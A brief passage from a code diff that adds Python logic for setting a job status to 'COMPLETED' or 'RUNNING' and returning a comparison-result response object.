+        global_status = "COMPLETED"
+    else:
+        global_status = "RUNNING"
+
+    return PlCompareResultResponse(
+        pl_compare_id=pl_compare_id,
+        status=global_status,
+        lines=lines,
     )
